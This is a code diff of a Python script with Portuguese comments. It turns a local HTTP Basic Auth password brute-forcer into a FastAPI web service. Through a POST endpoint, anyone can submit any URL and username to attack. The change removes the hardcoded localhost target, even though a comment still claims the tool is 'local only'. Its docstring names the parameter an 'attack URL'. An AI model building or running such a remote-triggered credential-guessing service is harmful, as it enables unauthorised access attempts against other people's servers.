@@ -9,8 +9,8 @@ from fastapi import FastAPI
 from pydantic import BaseModel
 
 # Configurações
-URL = "http://localhost:8080/"  # URL do servidor protegido
-USERNAME = "root"
+#URL = "http://localhost:8080/"  # URL do servidor protegido
+#USERNAME = "root"
 CHARSET = string.ascii_lowercase + string.digits
 PASSWORD_LENGTH = 1  # Altere conforme necessário
 
@@ -22,7 +22,13 @@ def gerar_auth_header(username, password):
     return {"Authorization": f"Basic {credenciais_base64}"}
 
 # Brute-force local apenas
-def brute_force():
+def brute_force(USERNAME:str="root", URL:str="http://localhost:8080/"):
+    """
+    USERNAME: recebe o nome do utilizador
+    URL: url de ataque
+    """
+
+
     for combo in product(CHARSET, repeat=PASSWORD_LENGTH):
         guess = ''.join(combo)
         headers = gerar_auth_header(USERNAME, guess)
@@ -41,8 +47,8 @@ def brute_force():
     return None
 
 
-if __name__ == "__main__":
-    brute_force()
+#if __name__ == "__main__":
+    #brute_force()
 class Target(BaseModel):
     url: str
     name: str
@@ -53,5 +59,9 @@ app = FastAPI()
 
 @app.post("/target/")
 async def create_item(target: Target):
-    print("received url for atacking :", target)
+    print("received url for atacking :", target)    
+
+    url = target.url
+    name = target.name
+    brute_force(name, url)
     return target
